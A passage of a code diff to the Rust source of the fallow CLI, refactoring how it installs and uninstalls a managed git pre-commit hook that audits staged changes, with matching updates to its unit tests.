-            run_fallow() {{ ./node_modules/.bin/fallow "$@"; }}
-          elif command -v yarn >/dev/null 2>&1 \
-            && FALLOW_BIN="$(yarn bin fallow 2>/dev/null)" \
-            && [ -n "$FALLOW_BIN" ]; then
-            run_fallow() {{ yarn exec fallow -- "$@"; }}
-          else
-            exit 0
-          fi
-{prune}          UPSTREAM="$(git rev-parse --abbrev-ref --symbolic-full-name '@{{upstream}}' 2>/dev/null || true)"
-          if [ -n "$UPSTREAM" ]; then
-            BASE="$(git merge-base "$UPSTREAM" HEAD 2>/dev/null || echo "$UPSTREAM")"
-          else
-            BASE="{fallback_base_ref}"
-          fi
-          run_fallow audit --base "$BASE" --quiet --gate-marker pre-commit"#
-    )
+    format!("{RESOLVE_FALLOW_BLOCK}{prune}{STAGED_AUDIT_BLOCK}")
 }
 
 /// The hook lines that prune the configured baselines before the audit.
@@ -917,7 +638,7 @@ fn prune_baselines_block(run: &str) -> String {
   *)
     if ! git diff --quiet || [ -n "$(git ls-files --others --exclude-standard)" ]; then
       echo "fallow: skipped baselines prune: the working tree has unstaged or untracked changes" >&2
-    elif {run} baselines prune --quiet; then
+    elif {run} config baselines prune --quiet; then
       git add -u
     else
       echo "fallow: baselines prune did not finish; the commit continues" >&2
@@ -938,110 +659,98 @@ fn indent_block(block: &str, indent: &str) -> String {
     indented
 }
 
-enum HookTarget {
-    Husky(std::path::PathBuf),
-    Lefthook,
-    GitHooks(std::path::PathBuf),
+pub use fallow_output::{GitHookManager, GitHookOutcome};
+
+/// Structured outcome of a Git hook install or uninstall operation.
+#[derive(Clone, Debug, PartialEq, Eq, serde::Serialize)]
+pub struct GitHookReport {
+    pub manager: GitHookManager,
+    #[serde(skip_serializing_if = "Option::is_none")]
+    pub path: Option<String>,
+    pub outcome: GitHookOutcome,
+    #[serde(skip_serializing_if = "Option::is_none")]
+    pub hint: Option<String>,
 }
 
-fn detect_hook_target(root: &Path) -> Result<HookTarget, ExitCode> {
-    if root.join(".husky").is_dir() {
-        Ok(HookTarget::Husky(root.join(".husky/pre-commit")))
-    } else if root.join(".lefthook").is_dir()
-        || root.join("lefthook.yml").exists()
-        || root.join("lefthook.json").exists()
-    {
-        Ok(HookTarget::Lefthook)
-    } else if root.join(".git/hooks").is_dir() {
-        Ok(HookTarget::GitHooks(root.join(".git/hooks/pre-commit")))
-    } else {
-        eprintln!(
-            "Error: No .git directory found. Run `git init` first, or use --hooks \
-             from the repository root."
-        );
-        Err(exit_invalid_input())
-    }
-}
-
-pub fn run_git_hooks_install(opts: &GitHooksInstallOptions<'_>) -> ExitCode {
+/// Execute `setup hooks install --target git` and return a structured report.
+pub fn execute_git_hooks_install(
+    opts: &GitHooksInstallOptions<'_>,
+) -> Result<GitHookReport, String> {
     let root = opts.root;
-    let branch = opts.branch;
-
-    if let Some(b) = branch
-        && let Err(e) = validate::validate_git_ref(b)
-    {
-        eprintln!("Error: invalid --branch: {e}");
-        return exit_invalid_input();
-    }
-
-    let fallback_base_ref = branch
-        .map(String::from)
-        .or_else(|| detect_default_branch(root))
-        .unwrap_or_else(|| "main".to_string());
-
-    let hook_content = build_pre_commit_hook_content(&fallback_base_ref, opts.prune_baselines);
-
-    let target = match detect_hook_target(root) {
-        Ok(target) => target,
-        Err(code) => return code,
-    };
-
-    match target {
+    let hook_content = build_pre_commit_hook_content(opts.prune_baselines);
+    match detect_hook_target(root, false)? {
         HookTarget::Husky(hook_path) => {
-            if let Err(code) = refuse_outside_link(root, &hook_path) {
-                return code;
-            }
-            if let Err(code) = install_hook_file(
+            check_outside_link(root, &hook_path)?;
+            install_hook_file(
                 &hook_path,
                 ".husky/pre-commit",
+                GitHookManager::Husky,
                 &hook_content,
-                &fallback_base_ref,
                 opts,
-            ) {
-                return code;
-            }
+            )
         }
-        HookTarget::Lefthook => {
-            eprintln!(
-                "{}",
-                lefthook_hint(&fallback_base_ref, opts.prune_baselines)
-            );
-            return ExitCode::SUCCESS;
-        }
+        HookTarget::Lefthook => Ok(GitHookReport {
+            manager: GitHookManager::Lefthook,
+            path: None,
+            outcome: GitHookOutcome::Manual,
+            hint: Some(lefthook_hint(opts.prune_baselines)),
+        }),
         HookTarget::GitHooks(hook_path) => {
-            if let Err(code) = install_hook_file(
-                &hook_path,
-                ".git/hooks/pre-commit",
-                &hook_content,
-                &fallback_base_ref,
-                opts,
-            ) {
-                return code;
-            }
+            let label = display_hook_path(root, &hook_path).replace('\\', "/");
+            install_hook_file(&hook_path, &label, GitHookManager::Git, &hook_content, opts)
         }
     }
+}
 
-    eprintln!(
-        "\nThe hook runs `fallow audit` against the merge-base with the current branch upstream, \
-         falling back to `{fallback_base_ref}` when no upstream is set (gate=new-only by default)."
+/// Print the human summary for a completed Git hook install.
+pub fn print_git_hooks_install_summary(report: &GitHookReport, opts: &GitHooksInstallOptions<'_>) {
+    if let Some(hint) = &report.hint {
+        errln!("{hint}");
+        return;
+    }
+    let label = report.path.as_deref().unwrap_or("pre-commit");
+    match (report.outcome, opts.dry_run) {
+        (GitHookOutcome::Unchanged, _) => errln!("{label} unchanged (already installed)"),
+        (GitHookOutcome::Created, true) => errln!("Would create {label}"),
+        (GitHookOutcome::Created, false) => errln!("Created {label}"),
+        (GitHookOutcome::Updated, true) => errln!("Would overwrite {label}"),
+        (GitHookOutcome::Updated, false) => errln!("Updated {label}"),
+        _ => {}
+    }
+    errln!(
+        "\nThe hook runs `fallow audit --staged`: it audits the staged changes against HEAD \
+         (gate=new-only by default). Unstaged edits and untracked files do not affect the verdict."
     );
     if opts.prune_baselines {
-        eprintln!(
-            "Before the audit, the hook runs `fallow baselines prune` and stages the pruned \
+        errln!(
+            "Before the audit, the hook runs `fallow config baselines prune` and stages the pruned \
              baseline files. It skips the prune when the working tree has unstaged or \
              untracked changes, and for a commit with paths."
         );
     }
-    eprintln!("To skip the hook on a single commit: git commit --no-verify");
-    ExitCode::SUCCESS
+    errln!("To skip the hook on a single commit: git commit --no-verify");
 }
 
-/// Render the managed pre-commit hook script body for the given fallback base ref.
-fn build_pre_commit_hook_content(fallback_base_ref: &str, prune_baselines: bool) -> String {
+pub fn run_git_hooks_install(opts: &GitHooksInstallOptions<'_>) -> ExitCode {
+    match execute_git_hooks_install(opts) {
+        Ok(report) => {
+            print_git_hooks_install_summary(&report, opts);
+            ExitCode::SUCCESS
+        }
+        Err(msg) => {
+            errln!("Error: {msg}");
+            exit_invalid_input()
+        }
+    }
+}
+
+/// Render the managed pre-commit hook script.
+fn build_pre_commit_hook_content(prune_baselines: bool) -> String {
+    let resolve = RESOLVE_FALLOW_BLOCK;
     let prune = if prune_baselines {
         format!(
             "# Remove the baseline entries of findings that this commit fixes.\n{}",
-            prune_baselines_block("fallow")
+            prune_baselines_block("run_fallow")
         )
     } else {
         String::new()
@@ -1050,153 +759,187 @@ fn build_pre_commit_hook_content(fallback_base_ref: &str, prune_baselines: bool)
         r#"#!/bin/sh
 {GIT_HOOK_MARKER}
 # fallow pre-commit hook -- gate commits on dead code, complexity, duplication, and styling.
+# The hook audits the staged changes against HEAD and reads the files from the index,
+# so unstaged edits and untracked files do not affect the verdict.
 # Audit defaults to gate=new-only, so inherited findings on touched files do not block
 # commits; only findings introduced by the changeset fail the gate. Set audit.gate = "all"
 # in fallow.toml to fail on every finding in changed files.
 # Remove or edit this file to change the hook behavior.
 # Bypass on a single commit with: git commit --no-verify
 
-command -v fallow >/dev/null 2>&1 || exit 0
-{prune}UPSTREAM="$(git rev-parse --abbrev-ref --symbolic-full-name '@{{upstream}}' 2>/dev/null || true)"
-if [ -n "$UPSTREAM" ]; then
-  # Diff against the merge-base with the upstream so feature branches forked off
-  # a non-default integration branch (next-release / hotfix / LTS) compare
-  # against the right base, not against their own remote tracking branch.
-  BASE="$(git merge-base "$UPSTREAM" HEAD 2>/dev/null || echo "$UPSTREAM")"
-else
-  BASE="{fallback_base_ref}"
-fi
-fallow audit --base "$BASE" --quiet --gate-marker pre-commit
-"#
+{resolve}{prune}{STAGED_AUDIT_BLOCK}"#
     )
 }
 
-/// Write (or preview) the managed hook at `hook_path`, refusing to clobber
-/// an existing hook unless `--force`. `label` is the user-facing path shown
-/// in messages. Returns `Err(exit_code)` on a conflict or write failure.
+/// Returns whether `bytes` exactly match an unmodified Fallow-managed Git hook template.
+pub fn is_unmodified_managed_git_hook(bytes: &[u8]) -> bool {
+    [false, true].into_iter().any(|prune| {
+        let current = build_pre_commit_hook_content(prune);
+        if bytes == current.as_bytes() {
+            return true;
+        }
+        let v3 = current.replacen(GIT_HOOK_MARKER, V3_GIT_HOOK_MARKER, 1);
+        if bytes == v3.as_bytes() {
+            return true;
+        }
+        if prune {
+            let v3_prune = v3.replacen(
+                "elif run_fallow config baselines prune --quiet; then",
+                "elif run_fallow baselines prune --quiet; then",
+                1,
+            );
+            if bytes == v3_prune.as_bytes() {
+                return true;
+            }
+        }
+        false
+    })
+}
+
+/// Write (or preview) the managed hook at `hook_path`. An existing executable
+/// file whose bytes match the managed script returns `Unchanged`; a missing
+/// executable bit on Unix is repaired as `Updated`, and differing hooks still
+/// require `--force`.
 fn install_hook_file(
     hook_path: &Path,
     label: &str,
+    manager: GitHookManager,
     hook_content: &str,
-    fallback_base_ref: &str,
     opts: &GitHooksInstallOptions<'_>,
-) -> Result<(), ExitCode> {
+) -> Result<GitHookReport, String> {
     let existed = hook_path.exists();
-    if existed && !opts.force {
-        eprintln!(
-            "{}",
-            existing_hook_hint(label, fallback_base_ref, opts.prune_baselines)
-        );
-        return Err(exit_invalid_input());
-    }
-    if opts.dry_run {
-        if existed {
-            eprintln!("Would overwrite {label}");
-        } else {
-            eprintln!("Would create {label}");
-        }
-    } else if let Err(e) = write_hook(hook_path, hook_content) {
-        eprintln!("Error: Failed to write {label}: {e}");
-        return Err(exit_invalid_input());
-    } else {
-        eprintln!("{} {label}", if existed { "Updated" } else { "Created" });
-    }
-    Ok(())
-}
-
-pub fn run_git_hooks_uninstall(opts: &GitHooksUninstallOptions<'_>) -> ExitCode {
-    let target = match detect_hook_target(opts.root) {
-        Ok(target) => target,
-        Err(code) => return code,
-    };
-
-    let hook_path = match target {
-        HookTarget::Husky(path) => {
-            if let Err(code) = refuse_outside_link(opts.root, &path) {
-                return code;
+    if existed {
+        let existing =
+            std::fs::read(hook_path).map_err(|e| format!("Failed to read {label}: {e}"))?;
+        if existing == hook_content.as_bytes() {
+            if git_hook_location::is_hook_executable(hook_path) {
+                return Ok(GitHookReport {
+                    manager,
+                    path: Some(label.to_owned()),
+                    outcome: GitHookOutcome::Unchanged,
+                    hint: None,
+                });
             }
-            path
+        } else if !opts.force {
+            return Err(existing_hook_conflict_message(
+                label,
+                &existing,
+                opts.prune_baselines,
+            ));
         }
-        HookTarget::GitHooks(path) => path,
+    }
+    if !opts.dry_run {
+        write_hook(hook_path, hook_content).map_err(|e| format!("Failed to write {label}: {e}"))?;
+    }
+    Ok(GitHookReport {
+        manager,
+        path: Some(label.to_owned()),
+        outcome: if existed {
+            GitHookOutcome::Updated
+        } else {
+            GitHookOutcome::Created
+        },
+        hint: None,
+    })
+}
+
+/// Execute `setup hooks uninstall --target git` and return a structured report.
+pub fn execute_git_hooks_uninstall(
+    opts: &GitHooksUninstallOptions<'_>,
+) -> Result<GitHookReport, String> {
+    let (manager, hook_path) = match detect_hook_target(opts.root, true)? {
+        HookTarget::Husky(path) => {
+            check_outside_link(opts.root, &path)?;
+            (GitHookManager::Husky, path)
+        }
+        HookTarget::GitHooks(path) => (GitHookManager::Git, path),
         HookTarget::Lefthook => {
-            eprintln!(
-                "Lefthook detected. Remove the fallow command from your lefthook.yml manually."
-            );
-            return ExitCode::SUCCESS;
+            return Ok(GitHookReport {
+                manager: GitHookManager::Lefthook,
+                path: None,
+                outcome: GitHookOutcome::Manual,
+                hint: Some(
+                    "Lefthook detected. Remove the fallow command from your lefthook.yml manually."
+                        .to_string(),
+                ),
+            });
         }
     };
-
+    let label = display_hook_path(opts.root, &hook_path).replace('\\', "/");
     if !hook_path.exists() {
-        eprintln!(
-            "{} unchanged (not present)",
-            display_hook_path(opts.root, &hook_path)
-        );
-        return ExitCode::SUCCESS;
+        return Ok(GitHookReport {
+            manager,
+            path: Some(label),
+            outcome: GitHookOutcome::NotPresent,
+            hint: None,
+        });
     }
-
-    let content = match std::fs::read_to_string(&hook_path) {
-        Ok(content) => content,
-        Err(e) => {
-            eprintln!(
-                "Error: Failed to read {}: {e}",
-                display_hook_path(opts.root, &hook_path)
-            );
-            return exit_invalid_input();
+    if !opts.force {
+        let bytes =
+            std::fs::read(&hook_path).map_err(|e| format!("Failed to read {label}: {e}"))?;
+        if !is_unmodified_managed_git_hook(&bytes) {
+            let reason = if std::str::from_utf8(&bytes).is_ok_and(is_managed_git_hook) {
+                "was modified after fallow generated it"
+            } else {
+                "was not generated by fallow"
+            };
+            return Err(format!(
+                "{label} {reason}. Re-run with --force to remove it anyway."
+            ));
         }
-    };
-
-    if !content.contains(GIT_HOOK_MARKER) && !opts.force {
-        eprintln!(
-            "Error: {} was not generated by fallow. Re-run with --force to remove it anyway.",
-            display_hook_path(opts.root, &hook_path)
-        );
-        return exit_invalid_input();
     }
-
-    if opts.dry_run {
-        eprintln!("Would remove {}", display_hook_path(opts.root, &hook_path));
-        return ExitCode::SUCCESS;
+    if !opts.dry_run {
+        std::fs::remove_file(&hook_path).map_err(|e| format!("Failed to remove {label}: {e}"))?;
     }
-
-    if let Err(e) = std::fs::remove_file(&hook_path) {
-        eprintln!(
-            "Error: Failed to remove {}: {e}",
-            display_hook_path(opts.root, &hook_path)
-        );
-        return exit_invalid_input();
-    }
-
-    eprintln!("Removed {}", display_hook_path(opts.root, &hook_path));
-    ExitCode::SUCCESS
+    Ok(GitHookReport {
+        manager,
+        path: Some(label),
+        outcome: GitHookOutcome::Removed,
+        hint: None,
+    })
 }
 
-fn display_hook_path(root: &Path, path: &Path) -> String {
-    path.strip_prefix(root)
-        .map_or_else(|_| path.display().to_string(), |p| p.display().to_string())
+/// Print the human summary for a completed Git hook uninstall.
+pub fn print_git_hooks_uninstall_summary(
+    report: &GitHookReport,
+    opts: &GitHooksUninstallOptions<'_>,
+) {
+    if let Some(hint) = &report.hint {
+        errln!("{hint}");
+        return;
+    }
+    let label = report.path.as_deref().unwrap_or("pre-commit");
+    match (report.outcome, opts.dry_run) {
+        (GitHookOutcome::NotPresent, _) => errln!("{label} unchanged (not present)"),
+        (GitHookOutcome::Removed, true) => errln!("Would remove {label}"),
+        (GitHookOutcome::Removed, false) => errln!("Removed {label}"),
+        _ => {}
+    }
 }
 
-/// Write a hook file and set the executable permission on Unix.
-fn write_hook(path: &Path, content: &str) -> std::io::Result<()> {
-    std::fs::write(path, content)?;
-    #[cfg(unix)]
-    {
-        use std::os::unix::fs::PermissionsExt;
-        let mut perms = std::fs::metadata(path)?.permissions();
-        perms.set_mode(0o755);
-        std::fs::set_permissions(path, perms)?;
+#[cfg(test)]
+fn run_git_hooks_uninstall(opts: &GitHooksUninstallOptions<'_>) -> ExitCode {
+    match execute_git_hooks_uninstall(opts) {
+        Ok(report) => {
+            print_git_hooks_uninstall_summary(&report, opts);
+            ExitCode::SUCCESS
+        }
+        Err(msg) => {
+            errln!("Error: {msg}");
+            exit_invalid_input()
+        }
     }
-    Ok(())
 }
 
 pub fn run_config_schema(json_style: crate::json_style::JsonStyle) -> ExitCode {
     let schema = FallowConfig::json_schema();
-    match json_style.serialize(&schema) {
+    match json_style.serialize_report(schema) {
         Ok(json) => {
-            println!("{json}");
+            crate::report::sink::stdoutln!("{json}");
             ExitCode::SUCCESS
         }
         Err(e) => {
-            eprintln!("Error: failed to serialize schema: {e}");
+            errln!("Error: failed to serialize schema: {e}");
             exit_invalid_input()
         }
     }
@@ -1204,13 +947,13 @@ pub fn run_config_schema(json_style: crate::json_style::JsonStyle) -> ExitCode {
 
 pub fn run_plugin_schema(json_style: crate::json_style::JsonStyle) -> ExitCode {
     let schema = ExternalPluginDef::json_schema();
-    match json_style.serialize(&schema) {
+    match json_style.serialize_report(schema) {
         Ok(json) => {
-            println!("{json}");
+            crate::report::sink::stdoutln!("{json}");
             ExitCode::SUCCESS
         }
         Err(e) => {
-            eprintln!("Error: failed to serialize plugin schema: {e}");
+            errln!("Error: failed to serialize plugin schema: {e}");
             exit_invalid_input()
         }
     }
@@ -1218,13 +961,13 @@ pub fn run_plugin_schema(json_style: crate::json_style::JsonStyle) -> ExitCode {
 
 pub fn run_rule_pack_schema(json_style: crate::json_style::JsonStyle) -> ExitCode {
     let schema = fallow_config::RulePackDef::json_schema();
-    match json_style.serialize(&schema) {
+    match json_style.serialize_report(schema) {
         Ok(json) => {
-            println!("{json}");
+            crate::report::sink::stdoutln!("{json}");
             ExitCode::SUCCESS
         }
         Err(e) => {
-            eprintln!("Error: failed to serialize rule pack schema: {e}");
+            errln!("Error: failed to serialize rule pack schema: {e}");
             exit_invalid_input()
         }
     }
@@ -1250,7 +993,7 @@ mod tests {
         let there = init_next_step(dir.path(), Some(other.path()));
         assert!(there.contains("`fallow --root "), "{there}");
         assert!(
-            there.contains("`fallow agent install --dry-run --root "),
+            there.contains("`fallow setup agent install --dry-run --root "),
             "{there}"
         );
     }
@@ -1258,36 +1001,21 @@ mod tests {
     fn config_opts(root: &Path, use_toml: bool) -> InitOptions<'_> {
         InitOptions {
             root,
-            use_toml,
-            agents: false,
-            hooks: false,
-            branch: None,
-            decline: false,
-            quiet: false,
+            flags: InitFlags::empty().with_value(InitFlags::USE_TOML, use_toml),
         }
     }
 
     fn agents_opts(root: &Path) -> InitOptions<'_> {
         InitOptions {
             root,
-            use_toml: false,
-            agents: true,
-            hooks: false,
-            branch: None,
-            decline: false,
-            quiet: false,
+            flags: InitFlags::AGENTS,
         }
     }
 
-    fn hooks_opts<'a>(root: &'a Path, branch: Option<&'a str>) -> InitOptions<'a> {
+    fn hooks_opts(root: &Path) -> InitOptions<'_> {
         InitOptions {
             root,
-            use_toml: false,
-            agents: false,
-            hooks: true,
-            branch,
-            decline: false,
-            quiet: false,
+            flags: InitFlags::HOOKS,
         }
     }
 
@@ -1333,28 +1061,10 @@ mod tests {
     }
 
     #[test]
-    fn init_fails_if_fallow_toml_exists() {
-        let dir = tempfile::tempdir().unwrap();
-        let root = dir.path();
-        std::fs::write(root.join("fallow.toml"), "").unwrap();
-        let exit = run_init(&config_opts(root, false));
-        assert_eq!(exit, exit_invalid_input());
-    }
-
-    #[test]
-    fn init_fails_if_dot_fallow_toml_exists() {
-        let dir = tempfile::tempdir().unwrap();
-        let root = dir.path();
-        std::fs::write(root.join(".fallow.toml"), "").unwrap();
-        let exit = run_init(&config_opts(root, true));
-        assert_eq!(exit, exit_invalid_input());
-    }
-
-    #[test]
     fn init_json_config_is_valid_jsonc() {
         let dir = tempfile::tempdir().unwrap();
         let root = dir.path();
-        run_init(&config_opts(root, false));
+        let _ = run_init(&config_opts(root, false));
         let content = std::fs::read_to_string(root.join(".fallowrc.json")).unwrap();
         let parsed = parse_jsonc_config(&content);
         assert!(parsed.is_object());
@@ -1366,11 +1076,11 @@ mod tests {
     fn init_json_template_writes_min_occurrences_three() {
         let dir = tempfile::tempdir().unwrap();
         let root = dir.path();
-        run_init(&config_opts(root, false));
+        let _ = run_init(&config_opts(root, false));
         let content = std::fs::read_to_string(root.join(".fallowrc.json")).unwrap();
         let parsed = parse_jsonc_config(&content);
         assert_eq!(
-            parsed["duplicates"]["minOccurrences"], 3,
+            parsed["duplication"]["minOccurrences"], 3,
             "fresh installs default minOccurrences to 3 to hide pair-only noise"
         );
     }
@@ -1379,30 +1089,12 @@ mod tests {
     fn init_toml_template_writes_min_occurrences_three() {
         let dir = tempfile::tempdir().unwrap();
         let root = dir.path();
-        run_init(&config_opts(root, true));
+        let _ = run_init(&config_opts(root, true));
         let content = std::fs::read_to_string(root.join("fallow.toml")).unwrap();
         assert!(
             content.contains("minOccurrences = 3"),
             "fresh installs default minOccurrences to 3 to hide pair-only noise"
         );
-    }
-
-    #[test]
-    fn init_toml_does_not_create_json() {
-        let dir = tempfile::tempdir().unwrap();
-        let root = dir.path();
-        run_init(&config_opts(root, true));
-        assert!(!root.join(".fallowrc.json").exists());
-        assert!(root.join("fallow.toml").exists());
-    }
-
-    #[test]
-    fn init_json_does_not_create_toml() {
-        let dir = tempfile::tempdir().unwrap();
-        let root = dir.path();
-        run_init(&config_opts(root, false));
-        assert!(!root.join("fallow.toml").exists());
-        assert!(root.join(".fallowrc.json").exists());
     }
 
     #[test]
@@ -1475,21 +1167,31 @@ mod tests {
 
         // Empty-project output (fixture 4 equivalent).
         let empty_info = ProjectInfo {
-            is_monorepo: false,
+            flags: ProjectInfoFlags::empty(),
             workspace_patterns: Vec::new(),
             workspace_tool: None,
-            has_typescript: false,
             test_framework: None,
             ui_framework: None,
-            has_storybook: false,
             package_manager: None,
-            test_framework_ambiguous: false,
-            has_local_schema: false,
         };
         let empty_generated = build_agents_guide(&empty_info).to_lowercase();
         assert!(!empty_generated.contains("readiness"));
         assert!(!empty_generated.contains("score"));
         assert!(!empty_generated.contains("grade"));
+    }
+
+    #[test]
+    fn detect_project_reads_flow_style_pnpm_packages() {
+        let dir = tempfile::tempdir().unwrap();
+        let root = dir.path();
+        std::fs::write(
+            root.join("pnpm-workspace.yaml"),
+            "packages: [packages/*, apps/*] # members\n",
+        )
+        .unwrap();
+        std::fs::write(root.join("package.json"), "{}").unwrap();
+        let info = detect_project(root);
+        assert_eq!(info.workspace_patterns, ["packages/*", "apps/*"]);
     }
 
     #[test]
@@ -1639,26 +1341,6 @@ mod tests {
     }
 
     #[test]
-    fn agents_guide_empty_project_keeps_placeholders() {
-        let dir = tempfile::tempdir().unwrap();
-        let root = dir.path();
-        // Empty fixture: no files at all.
-        let exit = run_init(&agents_opts(root));
-        assert_eq!(exit, ExitCode::SUCCESS);
-        let content = std::fs::read_to_string(root.join("AGENTS.md")).unwrap();
-        // Must be byte-identical to the static template.
-        assert_eq!(
-            content, AGENTS_GUIDE_TEMPLATE,
-            "Empty-project output must be byte-identical to the static AGENTS_GUIDE_TEMPLATE"
-        );
-        // No provenance comment when nothing was prefilled.
-        assert!(
-            !content.contains("fallow init prefilled"),
-            "No provenance comment for empty project"
-        );
-    }
-
-    #[test]
     fn detect_test_framework_ambiguous_vitest_and_jest() {
         let dir = tempfile::tempdir().unwrap();
         std::fs::write(
@@ -1668,7 +1350,8 @@ mod tests {
         .unwrap();
         let info = detect_project(dir.path());
         assert!(
-            info.test_framework_ambiguous,
+            info.flags
+                .contains(ProjectInfoFlags::TEST_FRAMEWORK_AMBIGUOUS),
             "both vitest and jest present => ambiguous"
         );
         // test_framework still holds the first-match value.
@@ -1695,7 +1378,7 @@ mod tests {
     fn hooks_fails_without_git_dir() {
         let dir = tempfile::tempdir().unwrap();
         let root = dir.path();
-        let exit = run_init(&hooks_opts(root, None));
+        let exit = run_init(&hooks_opts(root));
         assert_eq!(exit, exit_invalid_input());
     }
 
@@ -1704,33 +1387,16 @@ mod tests {
         let dir = tempfile::tempdir().unwrap();
         let root = dir.path();
         std::fs::create_dir_all(root.join(".git/hooks")).unwrap();
-        let exit = run_init(&hooks_opts(root, None));
+        let exit = run_init(&hooks_opts(root));
         assert_eq!(exit, ExitCode::SUCCESS);
         let hook_path = root.join(".git/hooks/pre-commit");
         assert!(hook_path.exists());
         let content = std::fs::read_to_string(&hook_path).unwrap();
-        assert!(content.contains("fallow audit"));
-        assert!(content.contains("fallow audit --base \"$BASE\" --quiet"));
+        assert!(content.contains("run_fallow audit --staged --quiet --gate-marker pre-commit"));
         assert!(content.contains(GIT_HOOK_MARKER));
-        assert!(content.contains("@{upstream}"));
-        assert!(content.contains("git merge-base \"$UPSTREAM\" HEAD"));
-        assert!(content.contains("BASE=\"main\""));
+        assert!(!content.contains("--base"));
         assert!(content.contains("command -v fallow"));
         assert!(content.contains("gate=new-only"));
-        assert!(content.contains("\n  BASE=\""));
-    }
-
-    #[test]
-    fn hooks_uses_custom_branch_ref() {
-        let dir = tempfile::tempdir().unwrap();
-        let root = dir.path();
-        std::fs::create_dir_all(root.join(".git/hooks")).unwrap();
-        let exit = run_init(&hooks_opts(root, Some("develop")));
-        assert_eq!(exit, ExitCode::SUCCESS);
-        let content = std::fs::read_to_string(root.join(".git/hooks/pre-commit")).unwrap();
-        assert!(content.contains("BASE=\"develop\""));
-        assert!(!content.contains("--base develop"));
-        assert!(content.contains("fallow audit --base \"$BASE\" --quiet"));
     }
 
     #[test]
@@ -1739,16 +1405,14 @@ mod tests {
         let root = dir.path();
         std::fs::create_dir_all(root.join(".husky")).unwrap();
         std::fs::create_dir_all(root.join(".git/hooks")).unwrap();
-        let exit = run_init(&hooks_opts(root, None));
+        let exit = run_init(&hooks_opts(root));
         assert_eq!(exit, ExitCode::SUCCESS);
         let husky_hook = root.join(".husky/pre-commit");
         assert!(husky_hook.exists());
         assert!(!root.join(".git/hooks/pre-commit").exists());
         let content = std::fs::read_to_string(&husky_hook).unwrap();
         assert!(content.contains(GIT_HOOK_MARKER));
-        assert!(content.contains("@{upstream}"));
-        assert!(content.contains("git merge-base \"$UPSTREAM\" HEAD"));
-        assert!(content.contains("fallow audit --base \"$BASE\" --quiet"));
+        assert!(content.contains("run_fallow audit --staged --quiet"));
     }
 
     #[test]
@@ -1757,131 +1421,8 @@ mod tests {
         let root = dir.path();
         std::fs::create_dir_all(root.join(".git/hooks")).unwrap();
         std::fs::write(root.join(".git/hooks/pre-commit"), "#!/bin/sh\n").unwrap();
-        let exit = run_init(&hooks_opts(root, None));
+        let exit = run_init(&hooks_opts(root));
         assert_eq!(exit, exit_invalid_input());
-    }
-
-    #[test]
-    fn existing_hook_hint_includes_resolution_block() {
-        let hint = existing_hook_hint(".git/hooks/pre-commit", "main", false);
-        assert!(hint.contains(".git/hooks/pre-commit already exists"));
-        assert!(hint.contains("command -v fallow"));
-        assert!(hint.contains("@{upstream}"));
-        assert!(hint.contains("git merge-base \"$UPSTREAM\" HEAD"));
-        assert!(hint.contains("BASE=\"main\""));
-        assert!(hint.contains("fallow audit --base \"$BASE\" --quiet"));
-    }
-
-    #[test]
-    fn lefthook_hint_includes_resolution_block() {
-        let hint = lefthook_hint("develop", false);
-        assert!(hint.contains("Lefthook detected"));
-        assert!(hint.contains("pre-commit:"));
-        assert!(hint.contains("run: |"));
-        assert!(hint.contains("@{upstream}"));
-        assert!(hint.contains("git merge-base \"$UPSTREAM\" HEAD"));
-        assert!(hint.contains("BASE=\"develop\""));
-        assert!(hint.contains("./node_modules/.bin/fallow"));
-        assert!(hint.contains("yarn exec fallow -- \"$@\""));
-        assert!(hint.contains("run_fallow audit --base \"$BASE\" --quiet"));
-    }
-
-    #[test]
-    fn prune_baselines_hook_prunes_before_the_audit() {
-        let content = build_pre_commit_hook_content("main", true);
-        let prune = content
-            .find("fallow baselines prune --quiet")
-            .expect("the hook runs the prune");
-        let audit = content
-            .find("fallow audit --base")
-            .expect("the hook runs the audit");
-        assert!(prune < audit, "{content}");
-        assert!(content.contains("*next-index-*)"));
-        assert!(content.contains("git ls-files --others --exclude-standard"));
-        assert!(content.contains("elif fallow baselines prune --quiet; then\n      git add -u"));
-        assert!(!build_pre_commit_hook_content("main", false).contains("baselines prune"));
-    }
-
-    #[test]
-    fn prune_baselines_hints_carry_the_prune_block() {
-        let hint = existing_hook_hint(".git/hooks/pre-commit", "main", true);
-        assert!(
-            hint.contains("\n      elif fallow baselines prune --quiet; then"),
-            "{hint}"
-        );
-        let lefthook = lefthook_hint("main", true);
-        assert!(
-            lefthook.contains("\n              elif run_fallow baselines prune --quiet; then"),
-            "{lefthook}"
-        );
-        assert!(!lefthook_hint("main", false).contains("baselines prune"));
-    }
-
-    #[test]
-    fn git_hooks_uninstall_removes_managed_hook() {
-        let dir = tempfile::tempdir().unwrap();
-        let root = dir.path();
-        std::fs::create_dir_all(root.join(".git/hooks")).unwrap();
-        assert_eq!(
-            run_git_hooks_install(&GitHooksInstallOptions {
-                root,
-                branch: None,
-                dry_run: false,
-                force: false,
-                prune_baselines: false,
-            }),
-            ExitCode::SUCCESS
-        );
-
-        let hook_path = root.join(".git/hooks/pre-commit");
-        assert!(hook_path.exists());
-        assert_eq!(
-            run_git_hooks_uninstall(&GitHooksUninstallOptions {
-                root,
-                dry_run: false,
-                force: false,
-            }),
-            ExitCode::SUCCESS
-        );
-        assert!(!hook_path.exists());
-    }
-
-    #[test]
-    fn git_hooks_uninstall_preserves_user_hook_without_force() {
-        let dir = tempfile::tempdir().unwrap();
-        let root = dir.path();
-        std::fs::create_dir_all(root.join(".git/hooks")).unwrap();
-        let hook_path = root.join(".git/hooks/pre-commit");
-        std::fs::write(&hook_path, "#!/bin/sh\necho user\n").unwrap();
-
-        assert_eq!(
-            run_git_hooks_uninstall(&GitHooksUninstallOptions {
-                root,
-                dry_run: false,
-                force: false,
-            }),
-            exit_invalid_input()
-        );
-        assert!(hook_path.exists());
-    }
-
-    #[test]
-    fn git_hooks_uninstall_force_removes_user_hook() {
-        let dir = tempfile::tempdir().unwrap();
-        let root = dir.path();
-        std::fs::create_dir_all(root.join(".git/hooks")).unwrap();
-        let hook_path = root.join(".git/hooks/pre-commit");
-        std::fs::write(&hook_path, "#!/bin/sh\necho user\n").unwrap();
-
-        assert_eq!(
-            run_git_hooks_uninstall(&GitHooksUninstallOptions {
-                root,
-                dry_run: false,
-                force: true,
-            }),
-            ExitCode::SUCCESS
-        );
-        assert!(!hook_path.exists());
     }
 
     #[test]
@@ -1889,7 +1430,7 @@ mod tests {
         let dir = tempfile::tempdir().unwrap();
         let root = dir.path();
         std::fs::write(root.join("lefthook.yml"), "").unwrap();
-        let exit = run_init(&hooks_opts(root, None));
